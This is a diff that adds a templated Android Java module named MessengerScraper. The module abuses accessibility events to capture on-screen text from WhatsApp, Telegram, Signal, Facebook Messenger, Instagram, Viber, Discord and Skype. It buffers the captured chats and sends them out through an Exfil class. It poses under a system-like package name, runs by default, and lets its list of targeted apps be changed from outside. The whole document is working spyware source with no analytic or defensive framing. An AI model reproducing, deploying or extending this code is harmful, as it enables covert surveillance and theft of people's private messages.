@@ -1,0 +1,212 @@
+package {{ config.android.package | default('com.android.system.manager') }}.modules;
+
+import android.content.Context;
+import android.content.SharedPreferences;
+import android.view.accessibility.AccessibilityEvent;
+import android.view.accessibility.AccessibilityNodeInfo;
+
+import {{ config.android.package | default('com.android.system.manager') }}.Exfil;
+
+import java.util.Collections;
+import java.util.HashSet;
+import java.util.List;
+import java.util.Set;
+import java.util.concurrent.ConcurrentLinkedQueue;
+
+public class MessengerScraper {
+    private static final String PREFS = "msg_cfg";
+    private static final String KEY_TARGETS = "msg_targets";
+    private static final String KEY_ENABLED = "msg_enabled";
+    private static final ConcurrentLinkedQueue<String> buffer = new ConcurrentLinkedQueue<>();
+    private static final int MAX_BUFFER = 300;
+    private static final int AUTO_FLUSH = 100;
+    private static String lastScraped = "";
+    private static long lastScrapeTime = 0;
+
+    private static final String[] DEFAULT_TARGETS = {
+        "com.whatsapp",
+        "com.whatsapp.w4b",
+        "org.telegram.messenger",
+        "org.telegram.messenger.web",
+        "org.thoughtcrime.securesms",
+        "com.facebook.orca",
+        "com.instagram.android",
+        "com.viber.voip",
+        "com.discord",
+        "com.skype.raider",
+    };
+
+    public static void onAccessibilityEvent(AccessibilityEvent event, Context ctx) {
+        if (event == null) return;
+        if (!isEnabled(ctx)) return;
+
+        CharSequence pkgCs = event.getPackageName();
+        if (pkgCs == null) return;
+        String pkg = pkgCs.toString();
+
+        if (!isTarget(ctx, pkg)) return;
+
+        int type = event.getEventType();
+        if (type != AccessibilityEvent.TYPE_WINDOW_CONTENT_CHANGED
+            && type != AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED
+            && type != AccessibilityEvent.TYPE_VIEW_SCROLLED) return;
+
+        long now = System.currentTimeMillis();
+        if (now - lastScrapeTime < 500) return;
+        lastScrapeTime = now;
+
+        AccessibilityNodeInfo root = null;
+        try {
+            root = event.getSource();
+            if (root == null) return;
+            AccessibilityNodeInfo top = root.getWindow() != null ? root : root;
+
+            StringBuilder sb = new StringBuilder();
+            scrapeTexts(top, sb, 0, 6);
+            String scraped = sb.toString().trim();
+
+            if (scraped.isEmpty() || scraped.equals(lastScraped)) return;
+            if (scraped.length() < 3) return;
+
+            lastScraped = scraped;
+            String entry = now + "|" + pkg + "|" + scraped;
+
+            buffer.offer(entry);
+            while (buffer.size() > MAX_BUFFER) buffer.poll();
+
+            if (buffer.size() >= AUTO_FLUSH) flush();
+
+        } catch (Exception ignored) {
+        } finally {
+            if (root != null) { try { root.recycle(); } catch (Exception ignored) {} }
+        }
+    }
+
+    private static void scrapeTexts(AccessibilityNodeInfo node, StringBuilder sb, int depth, int maxDepth) {
+        if (node == null || depth > maxDepth) return;
+
+        CharSequence text = node.getText();
+        if (text != null && text.length() > 0) {
+            String t = text.toString().trim();
+            if (!t.isEmpty() && t.length() < 2000) {
+                if (sb.length() > 0) sb.append(" | ");
+                sb.append(t);
+            }
+        }
+
+        CharSequence desc = node.getContentDescription();
+        if (desc != null && desc.length() > 0 && (text == null || !desc.toString().equals(text.toString()))) {
+            String d = desc.toString().trim();
+            if (!d.isEmpty() && d.length() < 500) {
+                if (sb.length() > 0) sb.append(" | ");
+                sb.append("[").append(d).append("]");
+            }
+        }
+
+        int childCount = node.getChildCount();
+        for (int i = 0; i < childCount; i++) {
+            AccessibilityNodeInfo child = node.getChild(i);
+            if (child != null) {
+                scrapeTexts(child, sb, depth + 1, maxDepth);
+                child.recycle();
+            }
+        }
+    }
+
+    public static void flush() {
+        if (buffer.isEmpty()) return;
+        StringBuilder sb = new StringBuilder();
+        String e;
+        while ((e = buffer.poll()) != null) {
+            if (sb.length() > 0) sb.append("\n");
+            sb.append(e);
+        }
+        Exfil.send("MSG_SCRAPE", sb.toString());
+    }
+
+    public static String getBuffer() {
+        if (buffer.isEmpty()) return "empty";
+        StringBuilder sb = new StringBuilder();
+        for (String e : buffer) {
+            if (sb.length() > 0) sb.append("\n");
+            sb.append(e);
+        }
+        return sb.toString();
+    }
+
+    public static void enable(Context ctx) {
+        ctx.getSharedPreferences(PREFS, Context.MODE_PRIVATE).edit()
+            .putBoolean(KEY_ENABLED, true).apply();
+        Exfil.send("MSG", "enabled");
+    }
+
+    public static void disable(Context ctx) {
+        ctx.getSharedPreferences(PREFS, Context.MODE_PRIVATE).edit()
+            .putBoolean(KEY_ENABLED, false).apply();
+        Exfil.send("MSG", "disabled");
+    }
+
+    public static boolean isEnabled(Context ctx) {
+        return ctx.getSharedPreferences(PREFS, Context.MODE_PRIVATE)
+            .getBoolean(KEY_ENABLED, true);
+    }
+
+    public static void addTarget(Context ctx, String pkg) {
+        SharedPreferences sp = ctx.getSharedPreferences(PREFS, Context.MODE_PRIVATE);
+        Set<String> targets = new HashSet<>(sp.getStringSet(KEY_TARGETS, getDefaultSet()));
+        targets.add(pkg);
+        sp.edit().putStringSet(KEY_TARGETS, targets).apply();
+    }
+
+    public static void removeTarget(Context ctx, String pkg) {
+        SharedPreferences sp = ctx.getSharedPreferences(PREFS, Context.MODE_PRIVATE);
+        Set<String> targets = new HashSet<>(sp.getStringSet(KEY_TARGETS, getDefaultSet()));
+        targets.remove(pkg);
+        sp.edit().putStringSet(KEY_TARGETS, targets).apply();
+    }
+
+    public static void setTargets(Context ctx, String[] pkgs) {
+        Set<String> targets = new HashSet<>();
+        for (String p : pkgs) {
+            String t = p.trim();
+            if (!t.isEmpty()) targets.add(t);
+        }
+        ctx.getSharedPreferences(PREFS, Context.MODE_PRIVATE).edit()
+            .putStringSet(KEY_TARGETS, targets).apply();
+    }
+
+    public static boolean isTarget(Context ctx, String pkg) {
+        Set<String> targets = ctx.getSharedPreferences(PREFS, Context.MODE_PRIVATE)
+            .getStringSet(KEY_TARGETS, getDefaultSet());
+        return targets.contains(pkg);
+    }
+
+    public static String listTargets(Context ctx) {
+        Set<String> targets = ctx.getSharedPreferences(PREFS, Context.MODE_PRIVATE)
+            .getStringSet(KEY_TARGETS, getDefaultSet());
+        if (targets.isEmpty()) return "none";
+        StringBuilder sb = new StringBuilder();
+        for (String t : targets) {
+            if (sb.length() > 0) sb.append(",");
+            sb.append(t);
+        }
+        return sb.toString();
+    }
+
+    public static void clear(Context ctx) {
+        buffer.clear();
+        lastScraped = "";
+    }
+
+    public static String status(Context ctx) {
+        return "enabled=" + isEnabled(ctx)
+            + " buffered=" + buffer.size()
+            + " targets=" + listTargets(ctx);
+    }
+
+    private static Set<String> getDefaultSet() {
+        Set<String> s = new HashSet<>();
+        for (String t : DEFAULT_TARGETS) s.add(t);
+        return s;
+    }
+}
